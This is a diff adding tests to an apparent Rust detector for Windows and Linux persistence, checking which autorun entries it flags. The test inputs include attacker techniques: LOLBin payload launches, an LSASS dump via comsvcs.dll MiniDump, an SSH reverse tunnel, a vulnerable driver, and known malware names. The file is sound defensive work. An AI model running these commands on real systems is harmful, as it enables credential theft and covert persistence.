@@ -201,8 +201,79 @@ fn the_attacks_are_flagged_and_the_ordinary_is_not_said_to_be_significant() {
 }
 
 /// Before the review of December 2026: 121 and 26.
-const MIN_ATTACKS_FLAGGED: usize = 148;
+const MIN_ATTACKS_FLAGGED: usize = 176;
 const MAX_ORDINARY_SIGNIFICANT: usize = 13;
+
+#[test]
+fn a_file_of_a_scratch_folder_named_in_a_command_is_said() {
+    for cmd in [
+        "forfiles /p c:\\windows\\system32 /m notepad.exe /c \"C:\\Users\\Public\\Music\\run.exe\"",
+        "pcalua.exe -a C:\\Users\\Public\\Documents\\payload.exe",
+        "odbcconf.exe /S /A {REGSVR \"C:\\Users\\Public\\o.dll\"}",
+        "cmstp.exe /ni /s C:\\Windows\\Temp\\c.inf",
+        "rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL C:\\Users\\Public\\x.cpl",
+    ] {
+        assert!(ids(RUN, cmd).contains(&"H3017"), "{cmd}: {:?}", ids(RUN, cmd));
+    }
+    assert!(ids(CRON, "User Cron: /usr/bin/java -jar /tmp/.j/agent.jar").contains(&"H3017"));
+    // what a command deletes, writes to, locks or logs is not what it runs
+    for (artifact, cmd) in [
+        (RUN, "C:\\Windows\\System32\\cmd.exe /q /c del /q \"C:\\Users\\Public\\Desktop\\setup.exe\""),
+        (RUN, "\"C:\\Program Files\\Vendor\\agent.exe\" --log C:\\Windows\\Temp\\agent.log"),
+        (CRON, "User Cron: /usr/local/bin/backup.sh > /tmp/backup.out 2>&1"),
+        (CRON, "User Cron: /usr/bin/flock -n /tmp/job.lock /usr/local/bin/job"),
+        (CRON, "User Cron: /usr/bin/find /tmp -type f -mtime +7 -delete"),
+        (CRON, "User Cron: /usr/sbin/tmpreaper 7d /var/tmp"),
+    ] {
+        assert!(!ids(artifact, cmd).contains(&"H3017"), "{cmd}: {:?}", ids(artifact, cmd));
+    }
+}
+
+#[test]
+fn names_that_say_what_an_entry_is() {
+    const SERVICE: &str = "windows:persistence:windows_service";
+    // one letter away from a binary of the system, wherever it is
+    for name in ["svchosts.exe", "scvhost.exe", "lsasss.exe", "cssrs.exe", "rundll32s.exe"] {
+        let cmd = format!("C:\\Windows\\System32\\{name} -k x");
+        assert_eq!(verdict(SERVICE, &cmd), Hunt::Significant, "{name}: {:?}", ids(SERVICE, &cmd));
+    }
+    for name in ["svchost.exe", "taskhostw.exe", "service.exe", "iexplore.exe", "myapp.exe", "dllhost.exe"] {
+        assert!(!ids(SERVICE, &format!("C:\\Windows\\System32\\{name}")).contains(&"H1021"), "{name}");
+    }
+    // a driver brought along to be abused speaks even from the folder of the drivers
+    assert_eq!(verdict(SERVICE, "\\??\\C:\\Windows\\System32\\drivers\\RTCore64.sys"), Hunt::Candidate);
+    assert_eq!(verdict("windows:persistence:netsh_helper_dll", "evilhelper.dll"), Hunt::Candidate);
+    assert!(!ids("windows:persistence:netsh_helper_dll", "ifmon.dll").contains(&"H1024"));
+    assert!(ids("windows:persistence:com_object_hijacking", "C:\\Windows\\System32\\scrobj.dll").contains(&"H1023"));
+    assert!(ids("windows:persistence:scheduled_task", "C:\\Windows\\System32\\OpenSSH\\ssh.exe -N -R 3389:127.0.0.1:3389 t@203.0.113.9").contains(&"H3018"));
+    assert!(!ids(RUN, "C:\\Windows\\System32\\OpenSSH\\ssh.exe -N -L 8080:127.0.0.1:80 t@203.0.113.9").contains(&"H3018"));
+    assert!(ids("windows:persistence:scheduled_task", "cmd.exe /c rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\x\\l.dmp full").contains(&"H1003"));
+    // Linux: families, a generator nobody ships, a second sshd, the key of a botnet
+    assert!(ids("linux:systemd:service", "Systemd Unit: bot.service (Desc: , Exec: /etc/kinsing)").contains(&"H2024"));
+    assert!(ids("linux:kernel:module_load", "Kernel Auto-load Module: diamorphine").contains(&"H2024"));
+    assert!(ids("linux:systemd:generator", "Systemd Generator Executable: /etc/systemd/system-generators/x-generator").contains(&"H2025"));
+    assert!(!ids("linux:systemd:generator", "Systemd Generator Executable: /usr/lib/systemd/system-generators/systemd-fstab-generator").contains(&"H2025"));
+    assert!(ids("linux:systemd:service", "Systemd Unit: h.service (Desc: x, Exec: /usr/sbin/sshd -o Port=2222 -D)").contains(&"H2026"));
+    assert!(!ids("linux:systemd:service", "Systemd Unit: ssh.service (Desc: OpenBSD Secure Shell server, Exec: /usr/sbin/sshd -D $SSHD_OPTS)").contains(&"H2026"));
+    assert!(ids("linux:ssh:authorized_key", "SSH Key (ssh-rsa) Comment: mdrfckr").contains(&"H2027"));
+    assert!(ids("linux:shell:unusual_location_execution", ".bashrc [line 131]: . /home/alice/.cache/.session/env").contains(&"H2030"));
+}
+
+#[test]
+fn a_line_of_sudoers_or_a_key_is_read_with_the_file_it_is_in() {
+    let at = |artifact: &str, value: &str, path: &str| hunted(&Entry { id: String::new(), artifact: artifact.into(), value: value.into(), path: path.into(), user: "root".into() });
+    const LINE: &str = "Sudoers [line 1]: admin ALL=(ALL) NOPASSWD: ALL";
+    // the account an image of a cloud gives sudo to, in the file that image writes; and the same line in somebody's own file
+    assert!(!at("linux:sudoers:nopasswd", LINE, "/etc/sudoers.d/90-cloud-init-users").1.contains(&"H2009"));
+    assert_eq!(at("linux:sudoers:nopasswd", LINE, "/etc/sudoers.d/zz-admin").0, Hunt::Candidate);
+    const KEY: &str = "SSH Key (ssh-rsa) Comment: www@build";
+    assert!(at("linux:ssh:authorized_key", KEY, "/var/www/.ssh/authorized_keys").1.contains(&"H2028"));
+    assert!(!at("linux:ssh:authorized_key", KEY, "/home/alice/.ssh/authorized_keys").1.contains(&"H2028"));
+    // a rule of udev of the machine's own that hands the command on
+    const RULE: &str = "Udev [line 1]: ACTION==\"add\", KERNEL==\"random\", RUN+=\"/usr/bin/systemd-run /opt/x run\"";
+    assert_eq!(at("linux:udev:run_action", RULE, "/etc/udev/rules.d/99-x.rules").0, Hunt::Candidate);
+    assert_ne!(at("linux:udev:run_action", RULE, "/lib/udev/rules.d/99-x.rules").0, Hunt::Candidate);
+}
 
 /// What the hunt says of one row, hunted alone.
 fn verdict(artifact: &str, command: &str) -> Hunt {
